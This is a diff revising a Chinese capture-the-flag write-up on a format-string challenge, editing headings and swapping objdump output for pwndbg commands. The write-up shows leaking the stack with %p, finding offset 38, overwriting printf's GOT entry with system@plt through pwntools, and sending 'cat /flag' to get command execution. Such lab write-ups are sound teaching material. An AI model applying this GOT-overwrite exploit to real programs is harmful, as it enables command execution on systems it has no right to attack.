@@ -2,8 +2,6 @@
 
 这题是格式化字符串，而且运气不错——改完 GOT 之后程序还会再 `printf` 一次，第二次输入直接就是命令。
 
-## 附件
-
 ```
 $ checksec --file=banner
     Arch:       amd64-64-little
@@ -39,7 +37,7 @@ ADCTF 横幅生成器 v0.4
 
 *图 1*
 
-## 标题里写 %p
+在标题里写 `%p.%p.%p`：
 
 ```
 横幅标题：
@@ -47,7 +45,7 @@ ADCTF 横幅生成器 v0.4
 0x7ffc1234.0x100.0x7f...
 ```
 
-数字出来了。Ghidra 里 `main` 是这样（这题没 strip，函数名都在）：
+数字出来了。Ghidra 里 `main` 是这样：
 
 ![main](images/02-main-ghidra.png)
 
@@ -55,34 +53,28 @@ ADCTF 横幅生成器 v0.4
 
 两次 `printf` 都直接拿用户输入当格式化字符串，后面没有参数，于是顺着栈往上读。`%p` 读，`%n` 写。
 
-## 偏移 38
-
-发一串 `%1$p` 到 `%40$p`，前面放 8 个 `A`：
-
-```
-%38$p = 0x4141414141414141
-```
-
-缓冲区开头的 8 个字节对应 `%38$n`。
+偏移是 38：发一串 `%1$p` 到 `%40$p`，前面放 8 个 `A`，`%38$p` 正好读回 `0x4141414141414141`，也就是缓冲区开头的 8 个字节对应 `%38$n`。
 
 ![offset](images/03-offset.png)
 
 *图 3：%38$p 就是我们填的 8 个 A*
 
-## 改哪个 GOT
-
-程序里 `printf` 和 `system` 都有：
+程序里 `printf` 和 `system` 都有，用 gdb 直接问地址：
 
 ```
-$ objdump -R banner | grep -E 'printf|system'
-0000000000404008 R_X86_64_JUMP_SLOT  system@GLIBC_2.2.5
-0000000000404010 R_X86_64_JUMP_SLOT  printf@GLIBC_2.2.5
+pwndbg> p printf
+$1 = {<text variable, no debug info>} 0x401050 <printf@plt>
+pwndbg> p system
+$2 = {<text variable, no debug info>} 0x401040 <system@plt>
+```
 
-$ objdump -d banner | grep '@plt>:'
-0000000000401030 <puts@plt>:
-0000000000401040 <system@plt>:
-0000000000401050 <printf@plt>:
-0000000000401060 <read@plt>:
+GOT 表里 `printf` 的位置也能直接看：
+
+```
+pwndbg> got
+[0x404008] system@GLIBC_2.2.5 -> 0x401046 (system@plt+6)
+[0x404010] printf@GLIBC_2.2.5 -> 0x401056 (printf@plt+6)
+[0x404018] read@GLIBC_2.2.5   -> 0x401066 (read@plt+6)
 ```
 
 把 `printf@got`（`0x404010`）写成 `system@plt`（`0x401040`），第二次 `printf(sign)` 就成了 `system(sign)`。
@@ -93,20 +85,13 @@ $ objdump -d banner | grep '@plt>:'
 
 *图 4：printf@got 和 system@plt*
 
-## 写 GOT
-
-要写 `0x404010 = 0x401040`，也就是 `40 10 40 00 00 00 00 00`：
-
-- 低 2 字节 `0x1040` = 4160
-- 高 2 字节 `0x0040` = 64
-
-`%hn` 一次写 2 字节，按顺序写两段就行。pwntools 一行：
+要写 `0x404010 = 0x401040`，也就是 `40 10 40 00 00 00 00 00`：低 2 字节 `0x1040` = 4160，高 2 字节 `0x0040` = 64。`%hn` 一次写 2 字节，按顺序写两段就行，pwntools 一行：
 
 ```python
 payload = fmtstr_payload(38, {0x404010: 0x401040})
 ```
 
-## exp
+完整 exp：
 
 ```python
 #!/usr/bin/env python3
@@ -131,9 +116,11 @@ sleep(0.3)
 p.sendline(b'cat /flag')
 
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
-
 ```
-## 跑一下
+
+第一次输入负责写 GOT，第二次输入就是 `system` 的参数。
+
+跑一下：
 
 ```
 $ python3 solve.py
